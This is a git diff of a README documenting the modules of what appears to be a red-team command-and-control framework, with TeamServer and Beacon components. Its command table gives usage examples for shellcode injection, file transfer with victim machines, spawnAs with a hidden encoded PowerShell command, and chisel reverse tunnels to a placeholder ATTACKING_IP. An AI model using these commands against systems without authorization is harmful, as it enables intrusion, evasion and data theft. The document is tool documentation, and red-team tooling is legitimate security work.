@@ -1,26 +1,28 @@
-# Modules introduction
+# Introduction
 
 Modules are additional functionalities for the TeamServer and the Beacon. They are libraries loaded dynamically at runtime. On the Beacon side they never touch the disk.
 
 They can be compiled 3 ways:
 
-* Linux library .so for the TeamServer that are loaded by the TeamServer at start. 
+* Linux library .so for the TeamServer that are loaded by the TeamServer at start. They are stored in TeamServerModules.
+
+![image](https://github.com/user-attachments/assets/080b03b8-91be-4f24-950c-97e3c79728e3)
 
 ![image](https://github.com/user-attachments/assets/1ba426b0-73da-4185-92c9-a31241363192)
 
-* Linux library .so for the Beacon that are loaded by the Beacon when send with the loadModule instruction. When compiled to this end they don't contain any static strings, and only the necessary functions.
+* Linux library .so for the Beacon, that are loaded by the Beacon when send with the loadModule instruction. When compiled to this end, they don't contain any static strings and only the necessary functions.
 
 ![image](https://github.com/user-attachments/assets/133fcb48-fe4c-4ce4-b44c-132c13fea83e)
 
-* Windows library .dll for the Breacon that are loaded by the Beacon when send with the loadModule instruction. When compiled to this end they don't contain any static strings, and only the necessary functions.
+* Windows library .dll for the Beacon, that are loaded by the Beacon when send with the loadModule instruction. When compiled to this end, they don't contain any static strings, and only the necessary functions.
 
 ![image](https://github.com/user-attachments/assets/b98c0544-498c-43bb-b2b3-d5cebc397d6b)
 
-The same files are compile in 3 different way to produce the 3 modules. For OPSEC reason modules are identified by name on the TeamServer side and by hash on the Beacon side. In the same fashion error are represented by integer Beacon side and the translation is done TeamServer side avoiding as much as possible static strings on the victime side.
+The same files are compile in 3 different ways for OPSEC considerations.
 
 # Implementation
 
-Modules are classes inheriting from ModuleCmd that implement 5 members and export a constructor function named moduleNameConstuctor:
+Modules are classes inheriting from ModuleCmd that implement 5 members functions and export a constructor function named moduleNameConstuctor:
 
 ![image](https://github.com/user-attachments/assets/487da9ef-c3ee-4d4d-a70c-50f6df716e1e)
 
@@ -72,16 +74,27 @@ int recurringExec (C2Message& c2RetMessage)
 
 Executed Beacon side in the case where their is a recurring action to be taken. For exemple the KeyLogger send any additional key pressed to the TeamServer each time their is a new communication made from the Beacon to the TeamServer.
 
-# Modules list
+# Inherent Modules
+
+Beacon spawn with whose modules already loaded, they are statically linked at runtime:
 
 | Modules          | Description      |
 | :--------------- | :--------------- |
 | loadModule       |Load module DLL file on the memory of the beacon, giving the beacon this capability.<br>Load the DLL from the given path, if it's not found try the default ../Modules/ path.exemple:<br> - loadModule /tools/PrintWorkingDirectory.dll|
+| unloadModule     |Unload module DLL loaded by loadModule.|
+| socks            |Start a socks5 server on the TeamServer and tunnel the traffic to the Beacon.<br>The tunneling is done using the communication protocol of the beacon.<br>Only one socks5 server can be opened at a time.<br>exemple:<br> - socks start 1080 <br> - socks stop|
+| listener         |Start a tcp or smb listener on the beacon.|
+| listener         |Start a tcp or smb listener on the beacon.|
+
+
+# Modules list
+
+| Modules          | Description      |
+| :--------------- | :--------------- |
 | assemblyExec     |Execute shellcode in a process (notepad.exe), wait for the end of execution or a timeout (120 sec). Retrieve the output.<br>Use -r to use a shellcode file.<br>If -e or -d are given, use donut to create the shellcode.<br>exemple:<br>- assemblyExec -r ./shellcode.bin<br>- assemblyExec -e ./program.exe arg1 arg2...<br>- assemblyExec -e ./Seatbelt.exe -group=system<br>- assemblyExec -d ./test.dll method arg1 arg2...|
 | upload           |Upload a file from the attacker machine to the victime machine<br>exemple:<br>- upload c:\temp\toto.exe c:\temp\toto.exe|
 | download         |Download a file from victime machine to the attacker machine<br>exemple:<br>- download c:\temp\toto.exe c:\temp\toto.exe|
 | run              |Run new process on the system.<br>If the cmd is a system cmd use the following syntax 'cmd /c command'.<br>The beacon wait for the cmd to end and provide the output.'<br>exemple:<br> - run whoami<br> - run cmd /c dir<br> - run .\Seatbelt.exe -group=system|
-| script           | - |
 | inject           |Inject shellcode in the pid process. For linux must be root or at least have ptrace capability.<br>No output is provided.<br>Use -r to use a shellcode file.<br>If -e or -d are given, use donut to create the shellcode.<br>If pid is negative a new process is created for the injection.<br>exemple:<br>- inject -r ./calc.bin 2568<br>- inject -e ./beacon.exe pid arg1 arg2<br>- inject -d ./calc.dll pid method arg1 arg2|
 | pwd              |PrintWorkingDirectory|
 | cd               |ChangeDirectory|
@@ -98,4 +111,4 @@ Executed Beacon side in the case where their is a recurring action to be taken. 
 | spawnAs          |Launch a new process as another user, with the given credentials. <br>exemple:<br>- spawnAs DOMAIN\Username Password powershell.exe -nop -w hidden -e SQBFAFgAIAAoACgA...<br>- spawnAs .\Administrator Password C:\Users\Public\Documents\implant.exe|
 | chisel           |Launch chisel in a thread on the remote server.<br>No output is provided.<br>exemple:<br>- chisel status<br>- chisel stop pid<br>Reverse Socks Proxy:<br>- chisel /tools/chisel.exe client ATTACKING_IP:LISTEN_PORT R:socks<br>- On the attacking machine: chisel server -p LISTEN_PORT --reverse<br>Remote Port Forward:<br>- chisel /tools/chisel.exe client ATTACKING_IP:LISTEN_PORT R:LOCAL_PORT:TARGET_IP:REMOT_PORT<br>- On the attacking machine: chisel server -p LISTEN_PORT --reverse|
 | tree             |Tree|
-| socks            |Start a socks5 server on the TeamServer and tunnel the traffic to the Beacon.<br>The tunneling is done using the communication protocol of the beacon.<br>Only one socks5 server can be opened at a time.<br>exemple:<br> - socks start 1080 <br> - socks stop|
+
